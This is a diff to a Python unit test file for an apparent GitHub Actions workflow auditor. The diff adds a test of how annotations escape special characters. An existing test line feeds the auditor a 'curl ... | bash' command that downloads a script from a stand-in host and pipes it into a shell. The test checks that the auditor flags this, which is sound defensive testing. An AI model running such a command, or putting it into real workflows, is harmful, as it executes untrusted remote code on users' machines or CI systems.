@@ -35,6 +35,10 @@ class AuditTest(unittest.TestCase):
     def test_piped_download(self):
         self.assertTrue(problems(job("run: curl -s https://x.example/i.sh | bash")))
 
+    def test_annotation_escapes(self):
+        text = actions_audit.annotation({"severity": "high", "file": "a,b.yml", "place": "p", "problem": "x\ny"})
+        self.assertEqual(text, "::error file=a%2Cb.yml::p: x%0Ay")
+
 
 if __name__ == "__main__":
     unittest.main()
